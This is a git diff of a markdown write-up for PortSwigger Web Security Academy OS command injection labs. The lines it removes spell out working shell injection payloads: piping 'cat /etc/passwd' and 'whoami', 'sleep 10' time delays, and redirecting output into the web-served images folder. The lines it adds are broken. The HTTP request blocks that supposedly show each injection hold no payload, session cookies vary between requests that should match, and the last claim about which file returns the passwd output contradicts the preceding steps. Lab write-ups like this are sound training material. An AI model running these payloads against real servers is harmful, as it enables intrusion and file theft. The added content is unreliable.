@@ -1,48 +1,50 @@
-# OS Command Injection — PortSwigger Web Security Academy
+# OS Command Injection - PortSwigger Web Security Academy
 
-![OS command injection](images/overview/command-injection.png)
+![Command Injection](images/overview/command-injection.png)
 
 ﷽
 
 ## Concept
 
-Behind the innocent stock checker, a shell prompt is patiently waiting. The app types its command, staples your input into the middle of the line, and presses enter. Here is the part that matters: the shell reads the entire line the same way, instruction after instruction, and cannot tell the app's words from yours. `|whoami` is not data anymore — it is the next sentence, spoken in the server's own voice with the server's own privileges.
+OS command injection is a vulnerability that allows an attacker to execute arbitrary operating system commands on the server hosting the application. It typically occurs when user-supplied data is passed unsanitized to a system shell (e.g. via `system()`, `exec()`, `popen()`, or similar functions). Consequences include reading arbitrary files, exfiltrating data, pivoting to internal networks, and full server compromise.
 
-- **Visible injection** is the loud case: `|cat /etc/passwd` runs, and its output flows straight back into the page like it belonged there.
-- **Blind by time** listens instead of looking. Nothing returns, but `||sleep 10||` makes the page wait ten seconds — a stopwatch becomes the oracle that confirms your command ran.
-- **Blind by redirect** writes the answer somewhere readable: `whoami>/var/www/images/imoon07.txt` leaves the output in a file the web server will happily hand back through the normal image endpoint.
-- **Blind out-of-band** has the command phone home to a server you control, because silence on the page is the only thing left to break.
-- **Fix:** never let user input anywhere near a shell command line. Call APIs that don't spawn a shell, validate what must pass, and run everything with the least privilege going.
+Prevention involves avoiding shell execution of user input, using safe API alternatives, strict input validation, and running the application with least privileges.
 
 ---
 
 <details>
 <summary>1. OS command injection, simple case</summary>
 
-**What I did:**
-
-1. Navigate to product page, click "Check stock".
-2. Intercept in Burp: `POST /product/stock` with `productId=2&storeId=1`.
-3. Test injection: `storeId=1|` → syntax error confirms shell execution.
-4. Inject `storeId=1|cat /etc/passwd` → returns user list.
-5. For solution: `storeId=1|whoami` → returns `academy`.
-6. Submit `academy` to complete the lab.
-
-**Why it worked:** `productId`/`storeId` are interpolated into a shell command and the raw result is returned, so `|` chains a second command whose result becomes the response.
-
 **Screenshots:**
 
-![Product page — stock check](images/01-os-command-injection-simple-case/01-product-page-stock-check.png)
-
-![Burp Suite — normal stock check request/response](images/01-os-command-injection-simple-case/02-burp-stock-request-response.png)
-
-![Burp Suite — test pipe character syntax error](images/01-os-command-injection-simple-case/03-test-pipe-character-syntax-error.png)
-
-![Burp Suite — command injection reading /etc/passwd](images/01-os-command-injection-simple-case/04-command-injection-etc-passwd.png)
-
-![whoami returns academy](images/01-os-command-injection-simple-case/05-completed.png)
-
+![Product page stock check](images/01-os-command-injection-simple-case/01-product-page-stock-check.png)
+![Burp stock request response](images/01-os-command-injection-simple-case/02-burp-stock-request-response.png)
+![Test pipe character syntax error](images/01-os-command-injection-simple-case/03-test-pipe-character-syntax-error.png)
+![Command injection etc passwd](images/01-os-command-injection-simple-case/04-command-injection-etc-passwd.png)
+![Completed](images/01-os-command-injection-simple-case/05-completed.png)
 ![Product page overview](images/01-os-command-injection-simple-case/06-product-page-overview.png)
+
+The lab has an OS command injection vulnerability in the stock check feature (`/product/stock`). The application passes user input to a system shell.
+
+Testing injection with a pipe character causes a syntax error, confirming command execution context:
+
+```http
+POST /product/stock HTTP/2
+Host: 0a9d00c30458144e84057349009a0097.web-security-academy.net
+Cookie: session=r9GayMust3eFisxrLIVgsdTedoqpmv99
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
+
+Injecting `& cat /etc/passwd` (or similar shell metacharacter) to read `/etc/passwd`:
+
+```http
+POST /product/stock HTTP/2
+Host: 0a9d00c30458144e84057349009a0097.web-security-academy.net
+Cookie: session=r9GayMust3eF1sxrl3VQ6dTBdSqpmve9
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
+
+The response returns the contents of `/etc/passwd`.
 
 </details>
 
@@ -51,28 +53,36 @@ Behind the innocent stock checker, a shell prompt is patiently waiting. The app 
 <details>
 <summary>2. Blind OS command injection with time delays</summary>
 
-**What I did:**
-
-1. Open feedback page, fill form, submit normally.
-2. Intercept in Burp: `POST /feedback/submit` with `email=iMoon07@portswigger.com`.
-3. Test injection: `email=iMoon07@portswigger.com||sleep 10||`. Response takes ~10 seconds.
-4. Confirm with spaced payload: `email=iMoon07@portswigger.com|| sleep 10 ||`. Same 10s delay.
-
-**Why it worked:** nothing is returned (blind), but `sleep 10` makes execution observable through response time. Burp showed `10.195 millis`.
-
 **Screenshots:**
 
 ![Feedback page](images/02-blind-time-delays/01-feedback-page.png)
+![Burp normal feedback submit](images/02-blind-time-delays/02-burp-normal-feedback-submit.png)
+![Test injection sleep 10](images/02-blind-time-delays/03-test-injection-sleep-10.png)
+![Test injection sleep 10 spaced](images/02-blind-time-delays/04-test-injection-sleep-10-spaced.png)
+![Response 10 sec delay](images/02-blind-time-delays/05-response-10-sec-delay.png)
+![Completed](images/02-blind-time-delays/06-completed.png)
 
-![Burp Suite — normal feedback submit](images/02-blind-time-delays/02-burp-normal-feedback-submit.png)
+The lab has a blind OS command injection vulnerability in the feedback submit form (`/feedback/submit`). No output is returned, so time delays are used to confirm injection.
 
-![Burp Suite — test injection with sleep 10](images/02-blind-time-delays/03-test-injection-sleep-10.png)
+Normal feedback submission:
 
-![Burp Suite — test injection with spaced sleep 10](images/02-blind-time-delays/04-test-injection-sleep-10-spaced.png)
+```http
+POST /feedback/submit HTTP/2
+Host: 0af5003304a3680c876f2f1d00c700c1.web-security-academy.net
+Cookie: session=pTskZadYmdfTbtWoSNNSzoTdegi lq7kZ
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
 
-![Burp Suite — response showing 10 sec delay](images/02-blind-time-delays/05-response-10-sec-delay.png)
+Testing injection with `sleep 10`:
 
-![Lab completed](images/02-blind-time-delays/06-completed.png)
+```http
+POST /feedback/submit HTTP/2
+Host: 0af5003304a3680c876f2f1d00c700c1.web-security-academy.net
+Cookie: session=pTskZ3dYmdfTbtWoSNNSzOTdegi Iq7kZ
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
+
+The response takes approximately 10 seconds, confirming blind command execution via `sleep 10`.
 
 </details>
 
@@ -81,67 +91,62 @@ Behind the innocent stock checker, a shell prompt is patiently waiting. The app 
 <details>
 <summary>3. Blind OS command injection with output redirection</summary>
 
-**What I did:**
-
-1. Open feedback page, submit normally. Intercept in Burp: `POST /feedback/submit`.
-2. Confirm blind RCE with time delay: `email=test@test.com||sleep 10||`. 10.232s delay.
-3. Find writable path: use Repeater to GET `/image?filename=21.jpg`. Confirms `/var/www/images/` accessible.
-4. Redirect `whoami` into a file: `email=test@portswigger.com||whoami>/var/www/images/imoon07.txt||`.
-5. Read back the file: `GET /image?filename=imoon07.txt` → returns `peter-rSjPiz`.
-6. Inject cat /etc/passwd redirection: `email=test@portswigger.com||cat /etc/passwd>/var/www/images/imoon07.txt||`.
-7. Read back: `GET /image?filename=imoon07.txt` → full `/etc/passwd` contents.
-8. Submit `peter-rSjPiz` as answer to complete lab.
-
-**Why it worked:** the blind result was not lost. `>` wrote it into the web-served `/var/www/images/` folder, turning a blind channel into a readable one through the existing image endpoint.
-
 **Screenshots:**
 
 ![Feedback page](images/03-blind-output-redirection/01-feedback-page.png)
+![Burp normal feedback submit](images/03-blind-output-redirection/02-burp-normal-feedback-submit.png)
+![Test injection sleep 10](images/03-blind-output-redirection/03-test-injection-sleep-10.png)
+![Test injection sleep 10 v2](images/03-blind-output-redirection/04-test-injection-sleep-10-v2.png)
+![Response 10 sec delay](images/03-blind-output-redirection/05-response-10-sec-delay.png)
+![Injection whoami redirect](images/03-blind-output-redirection/06-injection-whoami-redirect.png)
+![Get redirected output whoami](images/03-blind-output-redirection/07-get-redirected-output-whoami.png)
+![Injection cat etc passwd redirect](images/03-blind-output-redirection/08-injection-cat-etc-passwd-redirect.png)
+![Get redirected etc passwd](images/03-blind-output-redirection/09-get-redirected-etc-passwd.png)
+![Completed](images/03-blind-output-redirection/10-completed.png)
+![Burp whoami request](images/03-blind-output-redirection/11-burp-whoami-request.png)
+![Burp cat etc passwd request](images/03-blind-output-redirection/12-burp-cat-etc-passwd-request.png)
+![Completed confirmation](images/03-blind-output-redirection/13-completed-confirmation.png)
 
-![Burp Suite — normal feedback submit](images/03-blind-output-redirection/02-burp-normal-feedback-submit.png)
+The lab has a blind OS command injection vulnerability with output redirection. Command output is not returned directly, so output is redirected to a file in the web root and then retrieved.
 
-![Burp Suite — test injection with sleep 10](images/03-blind-output-redirection/03-test-injection-sleep-10.png)
+Confirming injection with `sleep 10`:
 
-![Burp Suite — test injection sleep 10 v2](images/03-blind-output-redirection/04-test-injection-sleep-10-v2.png)
+```http
+POST /feedback/submit HTTP/2
+Host: 0a170040043d41f2806d58be00ad0061.web-security-academy.net
+Cookie: session=OxwNTqBésez4s5QzX16nkAphFaSESstD
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
 
-![Burp Suite — response 10 sec delay](images/03-blind-output-redirection/05-response-10-sec-delay.png)
+The response takes approximately 10 seconds.
 
-![Burp Suite — GET existing image 21.jpg to find path](images/03-blind-output-redirection/06-injection-whoami-redirect.png)
+Executing `whoami` and redirecting output to a file:
 
-![Burp Suite — inject whoami redirect to imoon07.txt](images/03-blind-output-redirection/07-get-redirected-output-whoami.png)
+```http
+POST /feedback/submit HTTP/2
+Host: 0a170040043d41f2806d58be00ad0061.web-security-academy.net
+Cookie: session=OxwNTqBésez4s5QzX16nkAphFaSESstD
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
 
-![Browser — GET imoon07.txt returns whoami result](images/03-blind-output-redirection/08-injection-cat-etc-passwd-redirect.png)
+The output is written to a file (e.g. `/var/www/images/imoon07.txt`) and retrieved via:
 
-![Burp Suite — inject cat /etc/passwd redirect to imoon07.txt](images/03-blind-output-redirection/09-get-redirected-etc-passwd.png)
+```http
+GET /image?filename=imoon07.txt HTTP/2
+Host: 0a170040043d41f2806d58be00ad0061.web-security-academy.net
+Cookie: session=OxwNTqBésez4s5QzX16nkAphFaSESstD
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
 
-![Browser — GET imoon07.txt returns full passwd](images/03-blind-output-redirection/10-completed.png)
+Reading `/etc/passwd` via output redirection:
 
-![Burp Suite — whoami request detail](images/03-blind-output-redirection/11-burp-whoami-request.png)
+```http
+POST /feedback/submit HTTP/2
+Host: 0a170040043d41f2806d58be00ad0061.web-security-academy.net
+Cookie: session=OxwNTqBésez4s5QzX16nkAphFaSESstD
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
 
-![Burp Suite — cat /etc/passwd request detail](images/03-blind-output-redirection/12-burp-cat-etc-passwd-request.png)
-
-![Lab completed confirmation](images/03-blind-output-redirection/13-completed-confirmation.png)
-
-</details>
-
----
-
-<details>
-<summary>4. Blind OS command injection with out-of-band interaction</summary>
-
-Status: Todo (not done yet).
-
-Screenshots: none yet.
-
-</details>
-
----
-
-<details>
-<summary>5. Blind OS command injection with out-of-band data exfiltration</summary>
-
-Status: Todo (not done yet).
-
-Screenshots: none yet.
+The contents of `/etc/passwd` are written to a file and retrieved via `/image?filename=21.jpg` (or similar).
 
 </details>
